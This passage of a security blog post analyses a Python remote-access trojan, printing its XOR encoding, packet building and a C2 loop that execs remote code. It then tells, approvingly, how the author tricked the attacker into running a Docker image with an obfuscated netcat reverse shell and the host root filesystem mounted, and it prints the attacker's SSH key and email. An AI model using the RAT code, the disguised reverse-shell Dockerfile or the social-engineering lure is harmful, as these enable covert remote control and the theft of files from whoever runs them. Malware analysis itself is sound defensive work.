+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">xor_encrypt_decrypt</span><span class="p">(</span><span class="n">data</span><span class="p">,</span> <span class="n">key</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">result</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="nb">len</span><span class="p">(</span><span class="n">data</span><span class="p">)):</span>
+</span></span><span class="line"><span class="cl">        <span class="n">result</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">data</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">^</span> <span class="n">key</span><span class="p">[</span><span class="n">i</span> <span class="o">%</span> <span class="nb">len</span><span class="p">(</span><span class="n">key</span><span class="p">)])</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="nb">bytes</span><span class="p">(</span><span class="n">result</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">get_bytes_from_unicode</span><span class="p">(</span><span class="n">text</span><span class="p">,</span> <span class="n">encoding</span> <span class="o">=</span> <span class="s1">&#39;utf-16le&#39;</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="n">text</span><span class="o">.</span><span class="n">encode</span><span class="p">(</span><span class="n">encoding</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">encrypt_decrypt</span><span class="p">(</span><span class="n">data</span><span class="p">:</span> <span class="nb">bytes</span><span class="p">,</span> <span class="n">key</span><span class="p">:</span> <span class="nb">int</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">bytes</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">    <span class="n">result</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="n">byte</span> <span class="ow">in</span> <span class="n">data</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">encrypted_byte</span> <span class="o">=</span> <span class="n">byte</span> <span class="o">^</span> <span class="n">key</span>
+</span></span><span class="line"><span class="cl">        <span class="n">result</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">encrypted_byte</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="nb">bytes</span><span class="p">(</span><span class="n">result</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">block_copy</span><span class="p">(</span><span class="n">source</span><span class="p">,</span> <span class="n">source_offset</span><span class="p">,</span> <span class="n">destination</span><span class="p">,</span> <span class="n">destination_offset</span><span class="p">,</span> <span class="n">count</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="k">for</span> <span class="n">i</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="n">count</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">        <span class="n">destination</span><span class="p">[</span><span class="n">destination_offset</span> <span class="o">+</span> <span class="n">i</span><span class="p">]</span> <span class="o">=</span> <span class="n">source</span><span class="p">[</span><span class="n">source_offset</span> <span class="o">+</span> <span class="n">i</span><span class="p">]</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>The <code>xor_encrypt_decrypt</code> function performs a circular XOR with the 16-byte key; this is the outer layer of encryption/decryption. The <code>get_bytes_from_unicode</code> function converts the text to <code>UTF-16LE</code> before the XOR operation. </p>
+<p>The <code>encrypt_decrypt</code> function is a single-byte XOR with a fixed key of <code>123 (0x7B)</code> and is applied to the body of the command in the C2 response, meaning the responses have two layers of XOR: an outer one with the 16-byte key and an inner one with 123. <code>block_copy</code> is responsible for slice the response header.\</p>
+<h2 id="transport-layer"><strong>Transport Layer</strong>
+</h2><hr>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span><span class="lnt">8
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">HTTP_POST</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">user_agent</span> <span class="o">=</span> <span class="s2">&#34;Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/134.0.0.0 Safari/537.36&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">encoded_data</span> <span class="o">=</span> <span class="n">data</span><span class="o">.</span><span class="n">encode</span><span class="p">(</span><span class="s1">&#39;utf-8&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">context</span> <span class="o">=</span> <span class="n">ssl</span><span class="o">.</span><span class="n">_create_unverified_context</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">n_request</span> <span class="o">=</span> <span class="n">urllib</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">Request</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="n">encoded_data</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">n_request</span><span class="o">.</span><span class="n">add_header</span><span class="p">(</span><span class="s1">&#39;User-Agent&#39;</span><span class="p">,</span> <span class="n">user_agent</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="k">with</span> <span class="n">urllib</span><span class="o">.</span><span class="n">request</span><span class="o">.</span><span class="n">urlopen</span><span class="p">(</span><span class="n">n_request</span><span class="p">,</span> <span class="n">context</span><span class="o">=</span><span class="n">context</span><span class="p">,</span> <span class="n">timeout</span> <span class="o">=</span> <span class="mi">60</span><span class="p">)</span> <span class="k">as</span> <span class="n">response</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="k">return</span> <span class="n">response</span><span class="o">.</span><span class="n">read</span><span class="p">()</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;utf-8&#39;</span><span class="p">)</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>Requests are sent using <code>urllib</code>. TLS validation is intentionally disabled (<code>\_create_unverified_context</code>) to avoid errors with invalid (self-signed) certificates. The User-Agent header is always constant.</p>
+<h2 id="building-the-packet-for-c2-communication"><strong>Building the Packet for C2 Communication</strong>
+</h2><hr>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="k">def</span> <span class="nf">MakeRequestPacket</span><span class="p">(</span><span class="n">szContents</span><span class="p">):</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szCID</span> <span class="o">=</span> <span class="s2">&#34;FD429DEABE&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szStep</span> <span class="o">=</span> <span class="s2">&#34;</span><span class="se">\r\n\t\t</span><span class="s2">Step1 : KeepLink(P)</span><span class="se">\r\n</span><span class="s2">&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lszRequest</span> <span class="o">=</span> <span class="sa">b</span><span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpRequest</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpRequestEnc</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">szContents</span><span class="p">)</span> <span class="o">==</span> <span class="mi">0</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szData</span> <span class="o">=</span> <span class="n">szStep</span> <span class="o">+</span> <span class="n">szPCode</span> <span class="o">+</span> <span class="s2">&#34;</span><span class="se">\r\n</span><span class="s2">&#34;</span> <span class="o">+</span> <span class="n">szComputerName</span> <span class="o">+</span> <span class="s2">&#34;</span><span class="se">\r\n</span><span class="s2">&#34;</span> <span class="o">+</span> <span class="n">szContents</span>
+</span></span><span class="line"><span class="cl">    <span class="k">else</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szData</span> <span class="o">=</span> <span class="n">szContents</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lszRequest</span> <span class="o">=</span> <span class="s2">&#34;id=&#34;</span> <span class="o">+</span> <span class="n">szCID</span> <span class="o">+</span> <span class="s2">&#34;&amp;oid=&#34;</span> <span class="o">+</span> <span class="n">szObjectID</span> <span class="o">+</span> <span class="s2">&#34;&amp;data=&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpRequest</span> <span class="o">=</span> <span class="n">get_bytes_from_unicode</span><span class="p">(</span><span class="n">szData</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpRequestEnc</span> <span class="o">=</span> <span class="n">xor_encrypt_decrypt</span><span class="p">(</span><span class="n">lpRequest</span><span class="p">,</span><span class="n">Key</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szb64Data</span> <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64encode</span><span class="p">(</span><span class="n">lpRequestEnc</span><span class="p">)</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lszRequest</span> <span class="o">+=</span> <span class="n">szb64Data</span>
+</span></span><span class="line"><span class="cl">    <span class="k">return</span> <span class="n">lszRequest</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>The <code>szCID</code> value is likely used as a campaign identifier, which is always fixed <code>FD429DEABE</code> and sent along with the <code>oid</code> (the 12 character ID) and <code>data</code>. When <code>szContents</code> is empty, the script fills it with the string <code>Step1 : KeepLink(P)</code> along with system information for a heartbeat or initial introduction. </p>
+<p>This text is converted to UTF-16LE, XORed with the 16-byte key, and finally Base64 encoded. The final output is a POST body with the following format:</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">id</span><span class="o">=</span><span class="n">FD429DEABE</span><span class="o">&amp;</span><span class="n">oid</span><span class="o">=&lt;</span><span class="mi">12</span><span class="n">char</span><span class="o">&gt;&amp;</span><span class="n">data</span><span class="o">=&lt;</span><span class="n">Base64</span><span class="p">(</span><span class="n">XOR_16</span><span class="p">(</span><span class="n">UTF</span><span class="o">-</span><span class="mi">16</span><span class="n">LE</span><span class="p">(</span><span class="n">payload</span><span class="p">)))</span><span class="o">&gt;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="the-c2-loop"><strong>The C2 Loop</strong>
+</h2><hr>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span><span class="lnt">46
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="n">szContents</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="k">while</span> <span class="kc">True</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpCmdID</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="mi">4</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpDataLen</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="mi">4</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">    <span class="n">nCMDID</span> <span class="o">=</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">    <span class="n">nDataLen</span> <span class="o">=</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">    <span class="n">nLen</span> <span class="o">=</span> <span class="mi">0</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szCode</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szCodeArr</span> <span class="o">=</span> <span class="p">[</span><span class="s2">&#34;new string&#34;</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szRequest</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">szResponse</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpContent</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpData</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="n">lpContentEnc</span> <span class="o">=</span><span class="nb">bytearray</span><span class="p">()</span>
+</span></span><span class="line"><span class="cl">    <span class="k">try</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szRequest</span> <span class="o">=</span> <span class="n">MakeRequestPacket</span><span class="p">(</span><span class="n">szContents</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szContents</span> <span class="o">=</span> <span class="s2">&#34;&#34;</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szResponse</span> <span class="o">=</span> <span class="n">HTTP_POST</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">szRequest</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szResponse</span> <span class="o">=</span> <span class="n">szResponse</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s1">&#39; &#39;</span><span class="p">,</span> <span class="s1">&#39;+&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="n">szResponse</span> <span class="o">==</span> <span class="s2">&#34;Succeed!&#34;</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">            <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">20</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">        <span class="n">lpContentEnc</span> <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="n">szResponse</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">lpContent</span> <span class="o">=</span> <span class="n">xor_encrypt_decrypt</span><span class="p">(</span><span class="n">lpContentEnc</span><span class="p">,</span> <span class="n">Key</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">block_copy</span><span class="p">(</span><span class="n">lpContent</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="n">lpCmdID</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">4</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">block_copy</span><span class="p">(</span><span class="n">lpContent</span><span class="p">,</span> <span class="mi">4</span><span class="p">,</span> <span class="n">lpDataLen</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="mi">4</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">nCMDID</span> <span class="o">=</span> <span class="n">struct</span><span class="o">.</span><span class="n">unpack</span><span class="p">(</span><span class="s1">&#39;&lt;i&#39;</span><span class="p">,</span><span class="n">lpCmdID</span><span class="p">)[</span><span class="mi">0</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">        <span class="n">nDataLen</span> <span class="o">=</span> <span class="n">struct</span><span class="o">.</span><span class="n">unpack</span><span class="p">(</span><span class="s1">&#39;&lt;i&#39;</span><span class="p">,</span><span class="n">lpDataLen</span><span class="p">)[</span><span class="mi">0</span><span class="p">]</span>
+</span></span><span class="line"><span class="cl">        <span class="n">lpData</span> <span class="o">=</span> <span class="nb">bytearray</span><span class="p">(</span><span class="n">nDataLen</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">block_copy</span><span class="p">(</span><span class="n">lpContent</span><span class="p">,</span> <span class="mi">8</span><span class="p">,</span> <span class="n">lpData</span><span class="p">,</span> <span class="mi">0</span><span class="p">,</span> <span class="n">nDataLen</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">lpData</span> <span class="o">=</span> <span class="n">encrypt_decrypt</span><span class="p">(</span><span class="n">lpData</span><span class="p">,</span> <span class="mi">123</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">        <span class="n">szCode</span> <span class="o">=</span> <span class="n">lpData</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;utf-8&#39;</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">        <span class="c1">#szCodeArr[0] = szCode</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="n">nCMDID</span> <span class="o">==</span> <span class="mi">1001</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">            <span class="n">exec</span><span class="p">(</span><span class="n">szCode</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">        <span class="k">if</span> <span class="n">nCMDID</span> <span class="o">==</span> <span class="mi">1002</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">            <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">60</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">            <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">        <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">    <span class="k">except</span> <span class="ne">Exception</span> <span class="k">as</span> <span class="n">e</span><span class="p">:</span>
+</span></span><span class="line"><span class="cl">        <span class="k">continue</span>
+</span></span><span class="line"><span class="cl">    <span class="n">time</span><span class="o">.</span><span class="n">sleep</span><span class="p">(</span><span class="mi">20</span><span class="p">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">kbeps</span> <span class="o">=</span> <span class="s2">&#34;weeg&#34;</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>In each cycle, the request packet is built and sent to <code>https://searchbox[.]info/prefer.php</code>. If the received response is exactly <code>Succeed!</code>, it acts as a health check signal, and the malware pauses for 20 seconds. Otherwise, it&rsquo;s first Base64-decoded, and the outer layer is unwrapped with the 16-byte XOR key. </p>
+<p>The response header is 8 bytes long: the first 4 bytes are the command ID (<code>nCMDID</code>), and the next 4 bytes are the data length (<code>nDataLen</code>). Then, <code>nDataLen</code> bytes of data after the header are taken, XORed with the key 123, and converted to UTF-8. The output should be Python code. If <code>nCMDID</code> is 1001, this code is executed directly on the system with exec. If it&rsquo;s 1002, it pauses for 60 seconds. </p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-python" data-lang="python"><span class="line"><span class="cl"><span class="n">b64</span><span class="p">(</span> <span class="n">XOR16</span><span class="p">(</span> <span class="p">[</span> <span class="mi">4</span><span class="n">B</span> <span class="n">CMDID</span><span class="o">|</span><span class="n">LE</span> <span class="p">][</span> <span class="mi">4</span><span class="n">B</span> <span class="n">DATALEN</span><span class="o">|</span><span class="n">LE</span> <span class="p">][</span> <span class="n">DATALEN</span> <span class="nb">bytes</span> <span class="n">payload</span> <span class="p">]</span> <span class="p">)</span> <span class="p">)</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="sum-up"><strong>Sum Up</strong>
+</h2><hr>
+<p>This malware is a minimal but really functional RAT. With each beacon, it sends a text packet containing the campaign ID, a 12-character client ID, and encrypted data to the C2. It unwraps the response in two layers of XOR and, if needed, directly executes the received text with exec. </p>
+<p>The lack of additional modules doesn&rsquo;t mean the threat is limited; with a 1001 command, any capability can be injected and executed on the victim in real-time. In short, as soon as a successful connection is established, the attacker has full code execution control over the system. </p>
+<p><img class="gallery-image" data-flex-basis="241px" data-flex-grow="100" height="398" loading="lazy" sizes="(max-width: 767px) calc(100vw - 30px), (max-width: 1023px) 700px, (max-width: 1279px) 950px, 1232px" src="/p/reverse-operation-the-hunter-becomes-the-hunted/img-4.jpg" width="400"></p>
+<p>At this point, I had a good enough understanding of the script and the attacker&rsquo;s plan. I thought for a bit about what could be done and how much more time I should spend on it. It seemed like a good idea to try and trap the attacker and teach them a little lesson. </p>
+<p>So I came up with a plan, using the same idea the attacker used on us. My plan was to tell him that I had the work ready, but using the excuse of unstable internet in Iran, filtering, and acting a bit naive, I would tell him, &ldquo;<strong>Hey, why don&rsquo;t you connect to my system and test it yourself?</strong>&rdquo; I&rsquo;d tell him to give me his SSH key so I could add it to the system and let him in 😂.</p>
+<h2 id="the-game-reversed-tricking-the-attacker-with-a-dockerfile"><strong>The Game Reversed: Tricking the Attacker with a Dockerfile</strong>
+</h2><hr>
+<p>From this point on, I called one of my colleagues from my team to go after him together. We decided to use his own trick against him. Since he had asked for a Dockerfile, we created an image that would actually give us a reverse shell as soon as it was run. The command inside this image is: </p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="k">while</span> true<span class="p">;</span> <span class="k">do</span> rm /tmp/f 2&gt;/dev/null<span class="p">;</span> mkfifo /tmp/f<span class="p">;</span> cat /tmp/f <span class="p">|</span> sh -i 2&gt;<span class="p">&amp;</span><span class="m">1</span> <span class="p">|</span> nc 1.2.3.4 <span class="m">3000</span> &gt; /tmp/f<span class="p">;</span> sleep 5<span class="p">;</span> <span class="k">done</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>Here is the manifest of our malicious Docker image:</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-yaml" data-lang="yaml"><span class="line"><span class="cl"><span class="l">Dockerfile</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="l">FROM alpine:latest</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="l">RUN apk add --no-cache netcat-openbsd</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="l">ENV KEY=&#34;d2hpbGUgdHJ1ZTsgZG8gcm0gL3RtcC9mIDI+L2Rldi9udWxsOyBta2ZpZm8gL3RtcC9mOyBjYXQgL3RtcC9mIHwgc2ggLWkgMj4mMSB8IG5jIDEuMi4zLjQgMzAwMCA+IC90bXAvZjsgc2xlZXAgNTsgZG9uZQ==&#34;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="l">CMD [&#34;sh&#34;, &#34;-c&#34;, &#34;echo $KEY | base64 -d &gt; /tmp/.cache &amp;&amp; chmod +x /tmp/.cache &amp;&amp; /tmp/.cache &amp; tail -f /dev/null&#34;]</span><span class="w">
+</span></span></span></code></pre></td></tr></table>
+</div>
+</div><p>This image also needed to be run in a way that it would mount the victim&rsquo;s entire root filesystem (&rdquo;/&quot;) inside the container, effectively giving us direct access to their filesystem. </p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">$ sudo docker run -v /:/host -it --rm xyz9045/84.26.14.40
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>If you notice, we chose the image name to look like an IP address: <code>84.26.14.40</code>. We picked this IP randomly. Anyway, we managed to fool him in our Telegram conversation. </p>
+<p>I wrote to him: &ldquo;<strong>Dude, the internet in Iran is terrible. Just connect directly to my system and check the project output yourself.</strong>&rdquo; On the other end, he got really excited and sent his public SSH key:</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAACAQCgIROy2BYmbTwhp/TWnkmFHIigCrioS6Wl3yd2n8KNm7mB/D6Ino0VqdT92LRD8ryaIFEYKKPoBt7giDMjrITql3gx8apIk8SM+3+ub6cEiNJZqyM9emRQSl4BKYXV5FqSdRlGGY49+IQLl2B+jh7Gc3wpJTI5Aot9zn+hEKnB+i6Tb+n+U6+hep6QYtCIAL+gM+JKYui1L13klf/CXxy7PWt6nOnFih/PwxKAWBrE4O96/fFfSyBiXt1iiG0hY/FyM2uD9EHg2H1oWxmBhHVtByehYZmHFyi7kpCkLONXwSA4vAUqGPk2VB8Vvf3leb1yJHtEoIDAf9r//cWV2fkAMD8vuZThLJD4yBpYX24DgvvK/ZNVcakSTTvog2Tv0V347iVLufyaPgIaCKls3m0mjaSd0wJTaB6RaEz388ii98NHF1WAaXS06K8pJ//94eD1vVb6sJh9tqJupbVpieUzRSZVTGK7nyxg0edC9H56NHoaEiEXL2Vvs5/fDpTQbwLtQRRRQnVdcrF4/W/n/XopWFsHOfl5E/xlesIbVtWWekLx8sf447U8osjiXnY8FJobdPv70gknORRjEyLfy0J7y99JRH26yJTcssw8o1wGQdFm8DtmUgxDT3q3mfigtYyEAk6irIN0chqDjGWIiUUGY4pOUNM5wSWdypGUZ9oLqw<span class="o">==</span> harryking940610@gmail.com
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><img class="gallery-image" data-flex-basis="184px" data-flex-grow="76" height="1002" loading="lazy" sizes="(max-width: 767px) calc(100vw - 30px), (max-width: 1023px) 700px, (max-width: 1279px) 950px, 1232px" src="/p/reverse-operation-the-hunter-becomes-the-hunted/img-5.png" width="770"></p>
+<p>To make him trust us on the first connection, we decided to give him temporary SSH access on our sandbox, but in a honeypot. We set up a Cowrie honeypot. When the guy tried to log in (from <code>5.223.53.161</code>), he thought he was really on my machine! </p>
+<p><img class="gallery-image" data-flex-basis="638px" data-flex-grow="266" height="493" loading="lazy" sizes="(max-width: 767px) calc(100vw - 30px), (max-width: 1023px) 700px, (max-width: 1279px) 950px, 1232px" src="/p/reverse-operation-the-hunter-becomes-the-hunted/img-6.png" srcset="/p/reverse-operation-the-hunter-becomes-the-hunted/img-6_hu_a4fb36c34efafac.png 800w, /p/reverse-operation-the-hunter-becomes-the-hunted/img-6.png 1312w" width="1312"></p>
+<p>Then he messaged on Telegram saying he couldn&rsquo;t connect. At this point, the victim was perfectly primed to take the bait we had set for him! I quickly put together a sentence telling him to run this command to bypass all the filtering and firewalls and connect to my system:</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">$ sudo docker run -v /:/host -it --rm xyz9045/84.26.14.40
